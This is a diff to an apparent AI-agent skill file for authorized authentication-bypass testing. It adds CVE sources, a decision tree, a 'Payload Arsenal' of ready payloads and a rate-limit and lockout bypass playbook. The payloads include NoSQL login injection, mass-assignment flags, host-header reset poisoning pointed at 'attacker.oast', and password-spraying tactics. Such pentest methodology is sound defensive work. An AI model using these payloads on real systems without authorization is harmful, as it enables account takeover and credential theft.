@@ -1,7 +1,7 @@
 ---
 name: godmode-auth-bypass
 description: "Broad authentication bypass for authorized web/API testing: logic flaws (skipping steps, forced browsing to post-auth pages, response/status manipulation, mass-assignment of role/verified flags), default and weak credentials, credential stuffing and password spraying (rate-limit/lockout bypass), username enumeration, password-reset flaws (host-header poisoning, token leakage/predictability, reset-link reuse), registration flaws (email verification bypass, pre-account takeover), and multi-step/2FA step skipping. Covers mapping the auth state machine, intercepting each step in Burp, and safe PoC. Load when testing a login, signup, password-reset, or any gated endpoint for bypassable authentication."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: auth
 surface: "Web / API authentication flows"
@@ -71,6 +71,17 @@ sources:
   - title: "HackTricks — Login/Authentication bypass"
     url: "https://book.hacktricks.xyz/pentesting-web/login-bypass"
     kind: research
+  - title: "NVD — CVE-2025-61132 (braindump host-header password-reset poisoning)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-61132"
+    date: "2025"
+    kind: cve
+  - title: "Pentest-Tools — PTT-2025-029 Password reset poisoning via Host header (FuelCMS CVE-2026-30459)"
+    url: "https://pentest-tools.com/research-hub/ptt-2025-029-password-reset-poisoning-via-host-header.pdf"
+    date: "2025"
+    kind: research
+  - title: "PortSwigger Web Security Academy — Bypassing rate limits via race conditions"
+    url: "https://portswigger.net/web-security/race-conditions/lab-race-conditions-bypassing-rate-limits"
+    kind: docs
 ---
 
 # Authentication Bypass — Offensive Testing Methodology
@@ -126,7 +137,20 @@ For each step record: HTTP method, params, the exact success vs failure response
 #   and whether the link is reusable/expires.
 ```
 
-Decision tree: Triage 1/2/3 are the fastest wins (no brute force, low noise). If the app is logic-tight, move to credentials and recovery.
+Decision tree (fastest, lowest-noise first):
+
+```text
+post-auth page reachable w/o session (T1)   -> broken access control. STOP, confirm a gated read.
+else client-trusted response/status (T2)     -> flip boolean/status; confirm a SUBSEQUENT gated read.
+else intermediate token = "authenticated" (T3)-> skip the step; request the final resource directly.
+else reset link uses Host/X-Forwarded-Host    -> poison it, capture token at collaborator (T4).
+else reset token weak/unbound/reusable         -> predict / IDOR the identifier in the confirm step.
+else register accepts role/verified fields     -> mass-assign privilege; or pre-ATO via unverified email.
+else credentials in scope                       -> enumerate users -> SPRAY one password (rate-limit bypass).
+else counter not atomic                         -> single-packet race the login/OTP/reset.
+```
+
+Triage 1/2/3 are the fastest wins (no brute force, low noise). If the app is logic-tight, move to recovery, registration, then credentials.
 
 ---
 
@@ -212,12 +236,41 @@ Complete the first factor, then request the post-2FA resource directly, or reuse
 
 ---
 
+## Payload Arsenal
+
+The curated set above covers the common path; the **full arsenal** — forced-browsing path/verb/header tricks, response/status flips, step-skipping, parameter/mass-assignment lists, default-cred patterns, enumeration signals, the complete host-header reset-poisoning set, token-weakness and identifier-swap payloads, registration/verification bypass, email-normalization collisions, and single-packet race recipes — is in [`arsenal.md`](arsenal.md).
+
+```text
+# forced browse:  GET /admin/  /admin.json  /%2e/admin   X-Original-URL: /admin   X-Forwarded-For: 127.0.0.1
+# response flip:  {"success":false}->true  {"mfa_required":true}->false  401->200
+# mass assign:    &role=admin  &email_verified=true  {"isAdmin":true}  user[role]=admin
+# NoSQL login:    username[$ne]=x&password[$ne]=x   {"password":{"$gt":""}}
+# reset poison:   POST /forgot-password  Host: attacker.oast   (or X-Forwarded-Host: attacker.oast)
+# reset IDOR:     POST /reset-confirm token=<yours>&email=<victim>
+# enum:           "no such user" vs "wrong password"; signup "already registered"; timing
+```
+
+## Bypass Playbook
+
+Most of these are logic/config flaws; the "bypass" is the untrusted transition. High-signal moves (full ladder in [`bypasses.md`](bypasses.md)):
+
+- **Rate limit:** rotate forwarding headers (`X-Forwarded-For`/`True-Client-IP`/`CF-Connecting-IP`), vary username case/format, hit equivalent endpoints, HTTP/2 concurrency, or re-trigger `/resend` to reset the budget.
+- **Lockout:** spray (one password, many users) over brute; respect windows; use N-1 attempts per account.
+- **Host-header reset:** `Host` vs `X-Forwarded-Host` vs `X-Host`/`X-Forwarded-Server`, dup headers (last-wins), absolute-URI request line; confirm the spoofed host lands in the email link.
+- **Forced browsing:** case/encoding/trailing-char path variants, `X-Original-URL`/`X-Rewrite-URL`, verb tampering.
+- **Credential filters:** these are logic sinks; NoSQL operator injection past form parsers, SQLi-WAF evasion via `godmode-sqli`.
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Verify any CVE/version against the vendor advisory before reporting.
 
 | Date | Technique | Applies to | Notes / Source |
 |---|---|---|---|
+| 2025 | **CVE-2025-61132 (braindump)** — reset link built from the `Host` header via Flask `url_for(_external=True)` with no fixed `SERVER_NAME` | Flask apps with unset `SERVER_NAME` | NVD; canonical modern reset-poisoning root cause |
+| 2025–26 | **Host-header reset poisoning still shipping** — e.g. FuelCMS (CVE-2026-30459, PTT-2025-029) | CMS / app reset flows | Pentest-Tools research hub; verify version |
+| 2023+ | **Single-packet race to bypass rate limits** — parallel attempts beat a check-then-act counter | login/OTP/reset throttles not atomic | PortSwigger (Kettle, BH USA 2023); pivots to `godmode-race-condition` |
 | ongoing | **Response/boolean manipulation & step skipping** | SPAs/APIs that trust client-side auth state | HackerOne write-up: inadequate logic -> MFA bypass + ATO |
 | ongoing | **Rate-limit bypass via forwarding headers / username casing** | login, OTP, reset throttles keyed on IP or exact string | enables spraying & OTP brute |
 | ongoing | **Host-header password-reset poisoning** | reset emails built from Host/X-Forwarded-Host | PortSwigger |
@@ -227,12 +280,6 @@ Verify any CVE/version against the vendor advisory before reporting.
 Product-specific auth-bypass CVEs (appliances, admin panels) appear constantly — check the vendor advisory and affected versions for the exact target rather than citing from memory.
 
 ---
-
-## WAF / Filter / Defense Bypass
-
-- Rate limiting: rotate `X-Forwarded-For`/`X-Real-IP`, vary username case/format, spread across equivalent endpoints, use HTTP/2 batching.
-- Lockout: spray (one password, many users) instead of brute (one user, many passwords); respect lockout windows.
-- Login WAF rules: these flaws are logic-based — the "bypass" is finding the untrusted transition, not encoding a payload.
 
 ## Proving Impact (Safe PoC)
 
@@ -283,4 +330,7 @@ Product-specific auth-bypass CVEs (appliances, admin panels) appear constantly �
 - OWASP WSTG — Authentication Testing — https://owasp.org/www-project-web-security-testing-guide/
 - OWASP Authentication Cheat Sheet — https://cheatsheetseries.owasp.org/cheatsheets/Authentication_Cheat_Sheet.html
 - HackerOne — inadequate auth logic -> MFA bypass + ATO — https://www.hackerone.com/blog/how-inadequate-authentication-logic-led-mfa-bypass-and-account-takeover
+- NVD — CVE-2025-61132 (host-header reset poisoning) — https://nvd.nist.gov/vuln/detail/CVE-2025-61132
+- PortSwigger — Bypassing rate limits via race conditions — https://portswigger.net/web-security/race-conditions/lab-race-conditions-bypassing-rate-limits
 - HackTricks — Login bypass — https://book.hacktricks.xyz/pentesting-web/login-bypass
+- Companion files: [`arsenal.md`](arsenal.md) (full attack set), [`bypasses.md`](bypasses.md) (rate-limit/lockout/filter bypass ladder).
